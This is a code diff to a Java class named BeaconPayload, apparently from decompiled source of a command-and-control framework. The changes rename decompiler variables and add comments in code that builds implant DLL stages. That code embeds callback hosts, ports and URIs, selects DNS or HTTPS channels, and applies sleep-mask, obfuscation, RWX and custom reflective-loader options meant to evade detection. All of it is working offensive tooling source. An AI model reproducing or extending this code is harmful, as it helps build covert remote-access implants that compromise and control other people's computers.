@@ -30,14 +30,14 @@ public class BeaconPayload extends BeaconConstants {
     protected String arch = null;
     protected AggressorClient client = null;
 
-    public BeaconPayload(ScListener var1, AggressorClient var2, String var3, int var4) {
-        this.listener = var1;
-        this.c2profile = var1.getProfile();
-        this.publickey = var1.getPublicKey();
+    public BeaconPayload(ScListener scListener, AggressorClient aggressorClient, String arch, int funk) {
+        this.listener = scListener;
+        this.c2profile = scListener.getProfile();
+        this.publickey = scListener.getPublicKey();
         this.pe = new MalleablePE(this.c2profile);
-        this.funk = var4;
-        this.arch = var3;
-        this.client = var2;
+        this.funk = funk;
+        this.arch = arch;
+        this.client = aggressorClient;
     }
 
     public static byte[] beacon_obfuscate(byte[] bytes) {
@@ -79,23 +79,25 @@ public class BeaconPayload extends BeaconConstants {
         }
     }
 
-    public BeaconDLL exportBeaconStageHTTP(int port, String callbackHosts, boolean var3, boolean isHTTPS) {
+    public BeaconDLL exportBeaconStageHTTP(int port, String callbackHosts, boolean isDNS, boolean isHTTPS) {
         AssertUtils.TestSetValue(this.arch, "x86, x64");
-        String template = "";
+        String fileName = "";
         if ("x86".equals(this.arch)) {
-            template = "resources/beacon.dll";
+            fileName = "resources/beacon.dll";
         } else if ("x64".equals(this.arch)) {
-            template = "resources/beacon.x64.dll";
+            fileName = "resources/beacon.x64.dll";
         }
 
         DevLog.log(DevLog.STORY.CS0216_TEST, this.getClass(), "exportBeaconStageHTTP", "Using BeaconDLL 001");
-        BeaconDLL beaconDLL = new BeaconDLL(template);
-        beaconDLL.originalDLL = this.exportBeaconStage(port, callbackHosts, var3, isHTTPS, template);
+
+        BeaconDLL beaconDLL = new BeaconDLL(fileName);
+        beaconDLL.originalDLL = this.exportBeaconStage(port, callbackHosts, isDNS, isHTTPS, fileName);
         beaconDLL.peProcessedDLL = this.pe.process(beaconDLL.originalDLL, this.arch);
+
         if (this.client == null) {
             DevLog.log(DevLog.STORY.CS0541, this.getClass(), "exportBeaconStageHTTP", "Using Default Loader: " + beaconDLL.fileName);
         } else {
-            beaconDLL.setCustomLoaderSize(this.listener.getCustomLoaderSizeKB(this.client, template, this.arch));
+            beaconDLL.setCustomLoaderSize(this.listener.getCustomLoaderSizeKB(this.client, fileName, this.arch));
             if (beaconDLL.usesCustomLoaderSize()) {
                 if ("x86".equals(this.arch)) {
                     beaconDLL.customFileName = "resources/beacon" + beaconDLL.getCustomLoaderExtension() + ".dll";
@@ -104,7 +106,7 @@ public class BeaconPayload extends BeaconConstants {
                 }
 
                 DevLog.log(DevLog.STORY.CS0541, this.getClass(), "exportBeaconStageHTTP", "Using Custom Ref Loader: " + beaconDLL.customFileName);
-                beaconDLL.customDLL = this.exportBeaconStage(port, callbackHosts, var3, isHTTPS, beaconDLL.customFileName);
+                beaconDLL.customDLL = this.exportBeaconStage(port, callbackHosts, isDNS, isHTTPS, beaconDLL.customFileName);
             }
         }
 
@@ -161,29 +163,30 @@ public class BeaconPayload extends BeaconConstants {
         if (!this.c2profile.option(".stage.sleep_mask")) {
             settings.addInt(41, 0);
         } else {
-            PEParser peParser = PEParser.load(SleevedResource.readResource(var2));
-            boolean var4 = this.c2profile.option(".stage.obfuscate");
-            boolean var5 = this.c2profile.option(".stage.userwx");
             settings.addInt(41, 1);
+
+            PEParser peParser = PEParser.load(SleevedResource.readResource(var2));
+            boolean obfuscate = this.c2profile.option(".stage.obfuscate");
+            boolean useRWX = this.c2profile.option(".stage.userwx");
             Packer packer = new Packer();
             packer.little();
-            if (!var4) {
+            if (!obfuscate) {
                 packer.addInt(0);
                 packer.addInt(4096);
             }
 
             for (Object o : peParser.SectionsTable()) {
-                String var8 = (String) o;
-                if (".text".equals(var8)) {
-                    if (var5) {
-                        packer.addInt(peParser.sectionAddress(var8));
+                String section = (String) o;
+                if (".text".equals(section)) {
+                    if (useRWX) {
+                        packer.addInt(peParser.sectionAddress(section));
                         packer.addInt(-1);
                         packer.addInt(-1);
-                        packer.addInt(peParser.sectionEnd(var8));
+                        packer.addInt(peParser.sectionEnd(section));
                     }
                 } else {
-                    packer.addInt(peParser.sectionAddress(var8));
-                    packer.addInt(peParser.sectionEnd(var8));
+                    packer.addInt(peParser.sectionAddress(section));
+                    packer.addInt(peParser.sectionEnd(section));
                 }
             }
 
@@ -277,9 +280,31 @@ public class BeaconPayload extends BeaconConstants {
         int length = 769;
         int flag = type.equals("tcp") ? 4 : 8;
 
+        /*
+        __debugbreak();
+        __nop();
+        __nop();
+        __nop();
+        __nop();
+        __nop();
+        __nop();
+        __nop();
+
+        File Type: COFF OBJECT
+        square:
+          0000000000000004: CC                 int         3
+          0000000000000005: 90                 nop
+          0000000000000006: 90                 nop
+          0000000000000007: 90                 nop
+          0000000000000008: 90                 nop
+          0000000000000009: 90                 nop
+          000000000000000A: 90                 nop
+          000000000000000B: 90                 nop
+         */
+
         byte[] bytes = new byte[length];
         for (int i = 0; i < bytes.length; ++i) {
-            bytes[i] = (byte) (i % flag == 0 ? -52 : -112);
+            bytes[i] = (byte) (i % flag == 0 ? -52 : -112);  // -52 => CC, -112 => 90
         }
 
         if (this.arch.equals("x64")) {
@@ -359,7 +384,7 @@ public class BeaconPayload extends BeaconConstants {
         return CommonUtils.patch(originalDll, sleepMaskPlaceholderArray, targetArray, targetArray.length);
     }
 
-    protected byte[] exportBeaconStage(int port, String callbackHosts, boolean var3, boolean var4, String template) {
+    protected byte[] exportBeaconStage(int port, String callbackHosts, boolean isDNS, boolean isHTTPS, String template) {
         try {
             byte[] dllContents = SleevedResource.readResource(template);
             String[] getUri = this.c2profile.getString(".http-get.uri").split(" ");
@@ -408,11 +433,11 @@ public class BeaconPayload extends BeaconConstants {
             }
 
             int var20 = 0;
-            if (var3) {
+            if (isDNS) {
                 var20 |= 1;
             }
 
-            if (var4) {
+            if (isHTTPS) {
                 var20 |= 8;
             }
 
@@ -440,7 +465,7 @@ public class BeaconPayload extends BeaconConstants {
             settings.addShort(38, this.c2profile.option(".stage.cleanup") ? 1 : 0);
             settings.addShort(39, this.c2profile.exerciseCFGCaution() ? 1 : 0);
             this.setupMaxRetryStrategy(settings, this.listener.getMaxRetryStrategy());
-            if (var3) {
+            if (isDNS) {
                 this.setupDNS(settings);
             } else {
                 this.setupHTTP(settings);
